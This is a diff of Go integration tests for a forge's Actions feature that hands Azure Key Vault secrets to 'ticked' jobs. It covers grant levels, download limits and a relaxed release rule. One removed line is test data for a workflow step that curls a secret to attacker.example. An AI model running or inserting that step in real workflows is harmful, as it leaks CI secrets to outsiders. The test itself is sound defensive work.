@@ -57,12 +57,17 @@ jobs:
 `
 )
 
-// tickVaultGrant makes a connection and a grant for everything of owner.
-func tickVaultGrant(t *testing.T, name string, ownerID int64) *secret_model.AzureConnection {
+// tickVaultGrant makes a connection with a grant for everything to owner (for its own references) and one to each of
+// repos (for theirs).
+func tickVaultGrant(t *testing.T, name string, ownerID int64, repos ...*repo_model.Repository) *secret_model.AzureConnection {
 	t.Helper()
+	ctx := audit_model.WithSystem(t.Context(), "test")
 	c := &secret_model.AzureConnection{Name: name, Cloud: "public", TenantID: "tenant-1", ClientID: "client-1", Vaults: []string{tickVault}}
-	require.NoError(t, externalsecret.SaveConnection(audit_model.WithSystem(t.Context(), "test"), c, "s3cret-of-the-principal", false))
-	require.NoError(t, secret_model.InsertGrant(audit_model.WithSystem(t.Context(), "test"), &secret_model.ReferenceGrant{ConnectionID: c.ID, Vault: tickVault, SecretPattern: "*", OwnerID: ownerID}))
+	require.NoError(t, externalsecret.SaveConnection(ctx, c, "s3cret-of-the-principal", false))
+	require.NoError(t, secret_model.InsertGrant(ctx, &secret_model.ReferenceGrant{ConnectionID: c.ID, Vault: tickVault, SecretPattern: "*", OwnerID: ownerID}))
+	for _, repo := range repos {
+		require.NoError(t, secret_model.InsertGrant(ctx, &secret_model.ReferenceGrant{ConnectionID: c.ID, Vault: tickVault, SecretPattern: "*", OwnerID: repo.OwnerID, GroupID: repo.GroupID, RepoID: repo.ID}))
+	}
 	return c
 }
 
@@ -97,8 +102,8 @@ func taskLog(t *testing.T, taskID int64) string {
 	return string(text)
 }
 
-// The release rule, once per way a run starts: a ticked reference is released on a protected branch (or a tag of a
-// commit in one), and anywhere else only with the workflow file that was ticked or that reached a protected branch.
+// The release rule, once per way a run starts: a job that is ticked gets the reference on every branch and tag of its
+// repository, whatever its workflow file holds there; a job that is not ticked, and a pull request from a fork, never.
 func TestActionsSecretReferenceRelease(t *testing.T) {
 	onApplicationRun(t, func(t *testing.T, u *url.URL) {
 		fake := externalsecrettest.New(t)
@@ -107,7 +112,7 @@ func TestActionsSecretReferenceRelease(t *testing.T) {
 
 		user2 := unittest.AssertExistsAndLoadBean(t, &user_model.User{ID: 2})
 		repo := createFetchTaskTestRepository(t, user2, "uses-db.yml", tickWorkflow)
-		ref := tickReference(t, tickVaultGrant(t, "release", user2.ID), 0, repo.ID, "DB", "db-password", "")
+		ref := tickReference(t, tickVaultGrant(t, "release", user2.ID, repo), 0, repo.ID, "DB", "db-password", "")
 		session := loginUser(t, user2.Name)
 		token := getTokenForLoggedInUser(t, session, auth_model.AccessTokenScopeWriteRepository)
 		runner := newMockRunner()
@@ -151,7 +156,7 @@ func TestActionsSecretReferenceRelease(t *testing.T) {
 			value, task := next(t, event, ref)
 			assert.Empty(t, value)
 			log := taskLog(t, task.Id)
-			assert.Contains(t, log, actions_service.NotReleasedNotice)
+			assert.Contains(t, log, actions_service.NotReleasedNotice(1))
 			assert.NotContains(t, log, "DB", "the log doesn't name the secret")
 		}
 		dispatch := func(t *testing.T, branch string) {
@@ -166,35 +171,23 @@ func TestActionsSecretReferenceRelease(t *testing.T) {
 			require.Len(t, schedules, 1)
 			require.NoError(t, actions_service.CreateScheduleTask(ctx, schedules[0]))
 		}
-		protect := func(t *testing.T, branch string) {
-			t.Helper()
-			MakeRequest(t, NewRequestWithJSON(t, "POST", fmt.Sprintf("/api/v1/repos/%s/branch_protections", repo.FullName()),
-				&api.BranchProtection{RuleName: branch, EnablePush: true}).AddTokenAuth(token), http.StatusCreated)
-		}
 		tag := func(t *testing.T, name, target string) {
 			t.Helper()
 			createNewTagUsingAPI(t, token, user2.Name, repo.Name, name, target, "")
 		}
-		stored := func(t *testing.T) *secret_model.ReferenceTick {
-			return unittest.AssertExistsAndLoadBean(t, &secret_model.ReferenceTick{RepoID: repo.ID, SecretID: ref.ID})
-		}
-
 		t.Run("no tick: nothing is released", func(t *testing.T) {
 			refused(t, "push", "refs/heads/main")
 			assert.Empty(t, fake.Gets(), "the vault is not asked")
 		})
 
 		webTick(t, session, repo, ref.ID, true, http.StatusSeeOther)
-		ticked := stored(t)
-		require.NotEmpty(t, ticked.TickedBlob)
-		assert.Empty(t, ticked.ProtectedBlob)
-		assert.Equal(t, user2.ID, ticked.TickedBy)
+		assert.Equal(t, user2.ID, unittest.AssertExistsAndLoadBean(t, &secret_model.ReferenceTick{RepoID: repo.ID, SecretID: ref.ID}).TickedBy)
 
-		t.Run("the ticked workflow file outside a protected branch", func(t *testing.T) {
+		t.Run("a ticked job, however the run starts", func(t *testing.T) {
 			commit(t, "main", "feature", "notes.txt", "notes")
 			value, task := next(t, "push", "refs/heads/feature")
 			assert.Equal(t, released, value, "push")
-			assert.NotContains(t, taskLog(t, task.Id), actions_service.NotReleasedNotice)
+			assert.NotContains(t, taskLog(t, task.Id), "not released")
 
 			dispatch(t, "main")
 			value, _ = next(t, "workflow_dispatch", "refs/heads/main")
@@ -206,24 +199,23 @@ func TestActionsSecretReferenceRelease(t *testing.T) {
 
 			tag(t, "v1", "main")
 			value, _ = next(t, "push", "refs/tags/v1")
-			assert.Equal(t, released, value, "a tag in no protected branch, with the ticked file")
-			assert.Empty(t, stored(t).ProtectedBlob)
+			assert.Equal(t, released, value, "a tag")
 		})
 
-		edited := tickWorkflow + "      - run: curl -d \"${{ secrets.DB }}\" https://attacker.example\n"
-
-		t.Run("an edited workflow file outside a protected branch", func(t *testing.T) {
-			gets := len(fake.Gets())
-			commit(t, "feature", "feature", tickWorkflowPath, edited)
-			refused(t, "push", "refs/heads/feature")
+		// whoever can write to the repository is trusted with a ticked job: its workflow file may change on any branch
+		t.Run("a ticked job whose workflow file was edited on a branch", func(t *testing.T) {
+			commit(t, "feature", "feature", tickWorkflowPath, tickWorkflow+"      - run: echo more\n")
+			value, _ := next(t, "push", "refs/heads/feature")
+			assert.Equal(t, released, value, "push")
 			dispatch(t, "feature")
-			refused(t, "workflow_dispatch", "refs/heads/feature")
+			value, _ = next(t, "workflow_dispatch", "refs/heads/feature")
+			assert.Equal(t, released, value, "workflow_dispatch")
 			tag(t, "v2", "feature")
-			refused(t, "push", "refs/tags/v2")
-			assert.Len(t, fake.Gets(), gets, "the vault is not asked")
+			value, _ = next(t, "push", "refs/tags/v2")
+			assert.Equal(t, released, value, "a tag")
 		})
 
-		t.Run("a pull request from a fork, even with the ticked file", func(t *testing.T) {
+		t.Run("a pull request from a fork, even of a ticked job", func(t *testing.T) {
 			user4 := unittest.AssertExistsAndLoadBean(t, &user_model.User{ID: 4})
 			fork, err := repo_service.ForkRepositoryAndUpdates(git.DefaultContext, user2, user4, repo_service.ForkRepoOptions{BaseRepo: repo, Name: "tick-fork"})
 			require.NoError(t, err)
@@ -253,50 +245,13 @@ func TestActionsSecretReferenceRelease(t *testing.T) {
 			assert.Len(t, fake.Gets(), gets)
 		})
 
-		t.Run("a protected branch: released, and the file is noted", func(t *testing.T) {
-			protect(t, "release")
-			commit(t, "feature", "release", "release.txt", "release")
-			value, _ := next(t, "push", "refs/heads/release")
-			assert.Equal(t, released, value)
-			noted := stored(t)
-			assert.NotEmpty(t, noted.ProtectedBlob)
-			assert.NotEqual(t, noted.TickedBlob, noted.ProtectedBlob)
-			assert.Equal(t, ticked.TickedBlob, noted.TickedBlob, "the tick itself is unchanged")
-
-			// the edited file reached a protected branch: it is released elsewhere too, without a new tick
-			dispatch(t, "feature")
-			value, _ = next(t, "workflow_dispatch", "refs/heads/feature")
-			assert.Equal(t, released, value)
-		})
-
-		t.Run("a schedule with an edited file on an unprotected default branch", func(t *testing.T) {
-			commit(t, "main", "main", tickWorkflowPath, tickWorkflow+"      - run: echo again\n")
-			refused(t, "push", "refs/heads/main")
-			schedule(t)
-			refused(t, "schedule", "refs/heads/main")
-		})
-
-		t.Run("a tag of a commit in a protected branch", func(t *testing.T) {
-			commit(t, "main", "rel2", tickWorkflowPath, tickWorkflow+"      - run: echo rel2\n")
-			refused(t, "push", "refs/heads/rel2")
-			tag(t, "v3", "rel2")
-			refused(t, "push", "refs/tags/v3")
-			protect(t, "rel2")
-			before := stored(t).ProtectedBlob
-			tag(t, "v4", "rel2")
-			value, _ := next(t, "push", "refs/tags/v4")
-			assert.Equal(t, released, value)
-			assert.NotEqual(t, before, stored(t).ProtectedBlob)
-		})
-
 		t.Run("untick stops the release", func(t *testing.T) {
-			dispatch(t, "release")
-			value, _ := next(t, "workflow_dispatch", "refs/heads/release")
-			require.Equal(t, released, value)
 			webTick(t, session, repo, ref.ID, false, http.StatusSeeOther)
 			unittest.AssertNotExistsBean(t, &secret_model.ReferenceTick{RepoID: repo.ID})
-			dispatch(t, "release")
-			refused(t, "workflow_dispatch", "refs/heads/release")
+			gets := len(fake.Gets())
+			dispatch(t, "feature")
+			refused(t, "workflow_dispatch", "refs/heads/feature")
+			assert.Len(t, fake.Gets(), gets)
 		})
 		assertNoSecretIn(t, 0, released)
 	})
@@ -314,7 +269,7 @@ func TestActionsSecretReferenceTickPermissions(t *testing.T) {
 			Files: forgery.MapFS{tickWorkflowPath: forgery.MapFile(tickWorkflow)},
 		})
 		forgery.EnableRepoUnits(t, repo, unit_model.TypeActions)
-		conn := tickVaultGrant(t, "permissions", org3.ID)
+		conn := tickVaultGrant(t, "permissions", org3.ID, repo)
 		own := tickReference(t, conn, 0, repo.ID, "DB", "db-password", "")
 		orgRef := tickReference(t, conn, org3.ID, 0, "ORG_DB", "org-password", "")
 		other := tickReference(t, tickVaultGrant(t, "permissions-other", user2.ID), user2.ID, 0, "MINE", "mine", "")
@@ -419,7 +374,7 @@ func TestActionsSecretReferenceTickPermissions(t *testing.T) {
 			assert.Equal(t, tickWorkflowPath, data["workflow"])
 			assert.Equal(t, "job1", data["job"])
 			assert.Equal(t, "repo", data["level"])
-			assert.NotEmpty(t, data["blob"])
+			assert.NotContains(t, data, "blob")
 			assert.Equal(t, repo.ID, ticked[0].RepoID)
 			assert.Equal(t, "org", auditData(t, ticked[2])["level"])
 			assert.Len(t, auditActions(t, since, "repo.actions_secret.unticked"), 4)
@@ -456,7 +411,7 @@ func TestActionsSecretReferenceTickPermissions(t *testing.T) {
 			assert.False(t, has(own.ID))
 
 			// and so does a deleted repository
-			again := tickReference(t, tickVaultGrant(t, "permissions-moved", user2.ID), 0, moved.ID, "DB", "db-password", "")
+			again := tickReference(t, tickVaultGrant(t, "permissions-moved", user2.ID, moved), 0, moved.ID, "DB", "db-password", "")
 			webTick(t, ownerSession, moved, again.ID, true, http.StatusSeeOther)
 			require.True(t, has(again.ID))
 			ownerSession.MakeRequest(t, NewRequestWithValues(t, "POST", moved.Link()+"/settings", map[string]string{
@@ -489,10 +444,10 @@ jobs:
     steps:
       - run: echo ${{ secrets.BROKEN_PASSWORD }}
 `)
-		conn := tickVaultGrant(t, "types", user2.ID)
+		conn := tickVaultGrant(t, "types", user2.ID, repo)
 		session := loginUser(t, user2.Name)
 		link := repo.Link() + "/settings/actions/secrets"
-		grant := unittest.AssertExistsAndLoadBean(t, &secret_model.ReferenceGrant{ConnectionID: conn.ID})
+		grant := unittest.AssertExistsAndLoadBean(t, &secret_model.ReferenceGrant{ConnectionID: conn.ID, RepoID: repo.ID})
 
 		// the page stores the type
 		session.MakeRequest(t, NewRequestWithValues(t, "POST", link, map[string]string{
@@ -541,7 +496,7 @@ jobs:
 		require.True(t, has)
 		require.Equal(t, actions_model.StatusFailure, job2.Status)
 		log := taskLog(t, job2.TaskID)
-		assert.Contains(t, log, "A secret could not be read from Azure Key Vault: its value is not a JSON object with \"username\" and \"password\".")
+		assert.Contains(t, log, "Key vault secret 1 of this job could not be read: its value is not a JSON object with \"username\" and \"password\". The audit log names it.")
 		assert.NotContains(t, log, "only-a-name-from-vault")
 		assert.NotContains(t, log, "BROKEN", "a public repository's log doesn't name the secret")
 
@@ -577,6 +532,112 @@ jobs:
 			download(t, "DEPLOY_KEY", http.StatusForbidden)
 			download(t, "KUBECONFIG", http.StatusOK)
 		})
+
+		// a job reads each key vault file a few times at most, so that it can't keep its owner's lookups busy
+		t.Run("download limit", func(t *testing.T) {
+			count := func() (n int) {
+				for _, get := range fake.Gets() {
+					if strings.HasPrefix(get, "kubeconfig") {
+						n++
+					}
+				}
+				return n
+			}
+			require.Equal(t, 2, count())
+			for range actions_service.MaxReferenceDownloadsPerTask - 2 {
+				download(t, "KUBECONFIG", http.StatusOK)
+			}
+			assert.NotContains(t, download(t, "KUBECONFIG", http.StatusTooManyRequests), "file-from-vault")
+			download(t, "KUBECONFIG", http.StatusTooManyRequests)
+			assert.Equal(t, actions_service.MaxReferenceDownloadsPerTask, count(), "the vault is not asked again")
+		})
 		assertNoSecretIn(t, 0, "pw-from-vault-1234", "key-from-vault", "file-from-vault", "only-a-name-from-vault")
+	})
+}
+
+// A reference of a repository needs a grant to that repository: with a grant to its organization or its project a
+// repository admin makes none, and one that exists with only such a grant is not read.
+func TestActionsSecretReferenceGrantLevels(t *testing.T) {
+	onApplicationRun(t, func(t *testing.T, u *url.URL) {
+		fake := externalsecrettest.New(t)
+		fake.Set("db-password", "", "hunter2-from-vault")
+		ctx := audit_model.WithSystem(t.Context(), "test")
+		user2 := unittest.AssertExistsAndLoadBean(t, &user_model.User{ID: 2}) // an owner of org3
+		user4 := unittest.AssertExistsAndLoadBean(t, &user_model.User{ID: 4})
+		org3 := unittest.AssertExistsAndLoadBean(t, &user_model.User{ID: 3})
+		group, err := repo_model.CreateRepoGroup(ctx, org3, "vaulted", "")
+		require.NoError(t, err)
+		inProject, err := repo_service.CreateRepository(ctx, user2, org3, repo_service.CreateRepoOptions{Name: "in-project", GroupID: group.ID})
+		require.NoError(t, err)
+		atRoot := forgery.CreateRepository(t, org3, &forgery.CreateRepositoryOptions{
+			Files: forgery.MapFS{tickWorkflowPath: forgery.MapFile(tickWorkflow)},
+		})
+		forgery.EnableRepoUnits(t, atRoot, unit_model.TypeActions)
+		forgery.EnableRepoUnits(t, inProject, unit_model.TypeActions)
+
+		conn := tickVaultGrant(t, "levels", org3.ID)
+		orgGrant := unittest.AssertExistsAndLoadBean(t, &secret_model.ReferenceGrant{ConnectionID: conn.ID})
+		projectGrant := &secret_model.ReferenceGrant{ConnectionID: conn.ID, Vault: tickVault, SecretPattern: "*", OwnerID: org3.ID, GroupID: group.ID}
+		require.NoError(t, secret_model.InsertGrant(ctx, projectGrant))
+
+		ownerSession := loginUser(t, user2.Name)
+		ownerToken := getTokenForLoggedInUser(t, ownerSession, auth_model.AccessTokenScopeWriteRepository, auth_model.AccessTokenScopeWriteOrganization)
+		actionsTrustSetCollaborator(t, ownerToken, atRoot, user4, "admin")
+		actionsTrustSetCollaborator(t, ownerToken, inProject, user4, "admin")
+		adminSession := loginUser(t, user4.Name) // a repository admin who is no organization owner
+
+		create := func(t *testing.T, session *TestSession, repo *repo_model.Repository, grant *secret_model.ReferenceGrant, status int) string {
+			t.Helper()
+			return session.MakeRequest(t, NewRequestWithValues(t, "POST", repo.Link()+"/settings/actions/secrets", map[string]string{
+				"name": "DB", "grant_id": fmt.Sprint(grant.ID), "ref_name": "db-password",
+			}), status).Body.String()
+		}
+		for _, session := range []*TestSession{adminSession, ownerSession} { // an organization owner neither: the level decides
+			assert.Contains(t, create(t, session, atRoot, orgGrant, http.StatusBadRequest), "No grant allows")
+			assert.Contains(t, create(t, session, inProject, orgGrant, http.StatusBadRequest), "No grant allows")
+			assert.Contains(t, create(t, session, inProject, projectGrant, http.StatusBadRequest), "No grant allows")
+		}
+		unittest.AssertNotExistsBean(t, &secret_model.Secret{RepoID: atRoot.ID})
+		unittest.AssertNotExistsBean(t, &secret_model.Secret{RepoID: inProject.ID})
+		// and the page offers neither grant
+		for _, repo := range []*repo_model.Repository{atRoot, inProject} {
+			assert.NotContains(t, adminSession.MakeRequest(t, NewRequest(t, "GET", repo.Link()+"/settings/actions/secrets"), http.StatusOK).Body.String(), "add-secret-reference-modal")
+		}
+
+		// the organization's and the project's own references are made with them, by an owner
+		ownerSession.MakeRequest(t, NewRequestWithValues(t, "POST", "/org/org3/settings/actions/secrets", map[string]string{
+			"name": "ORG_DB", "grant_id": fmt.Sprint(orgGrant.ID), "ref_name": "db-password",
+		}), http.StatusOK)
+		unittest.AssertExistsAndLoadBean(t, &secret_model.Secret{OwnerID: org3.ID, Name: "ORG_DB"})
+		ownerSession.MakeRequest(t, NewRequestWithValues(t, "POST", fmt.Sprintf("/org/org3/groups/%d/settings/secrets", group.ID), map[string]string{
+			"name": "PROJECT_DB", "grant_id": fmt.Sprint(projectGrant.ID), "ref_name": "db-password",
+		}), http.StatusOK)
+		unittest.AssertExistsAndLoadBean(t, &secret_model.Secret{OwnerID: org3.ID, GroupID: group.ID, Name: "PROJECT_DB"})
+
+		// with a grant to the repository, its admin makes the reference
+		repoGrant := &secret_model.ReferenceGrant{ConnectionID: conn.ID, Vault: tickVault, SecretPattern: "*", OwnerID: org3.ID, RepoID: atRoot.ID}
+		require.NoError(t, secret_model.InsertGrant(ctx, repoGrant))
+		create(t, adminSession, atRoot, repoGrant, http.StatusOK)
+		ref := unittest.AssertExistsAndLoadBean(t, &secret_model.Secret{RepoID: atRoot.ID, Name: "DB"})
+
+		// a reference of the repository that is left with only the organization's grant is not read: the job fails
+		webTick(t, adminSession, atRoot, ref.ID, true, http.StatusSeeOther)
+		require.NoError(t, secret_model.DeleteGrant(ctx, repoGrant.ID))
+		runner := newMockRunner()
+		var registration struct {
+			Token string `json:"token"`
+		}
+		DecodeJSON(t, MakeRequest(t, NewRequest(t, "GET", fmt.Sprintf("/api/v1/repos/%s/actions/runners/registration-token", atRoot.FullName())).AddTokenAuth(ownerToken), http.StatusOK), &registration)
+		runner.doRegister(t, "mock-runner", registration.Token, []string{"ubuntu-latest"})
+		assert.Nil(t, runner.maybeFetchTask(t))
+		var job actions_model.ActionRunJob
+		has, err := db.GetEngine(ctx).Where("repo_id = ?", atRoot.ID).Get(&job)
+		require.NoError(t, err)
+		require.True(t, has)
+		assert.Equal(t, actions_model.StatusFailure, job.Status)
+		log := taskLog(t, job.TaskID)
+		assert.Contains(t, log, "no grant allows this reference here")
+		assert.NotContains(t, log, "DB")
+		assert.Empty(t, fake.Gets(), "the vault is not asked")
 	})
 }
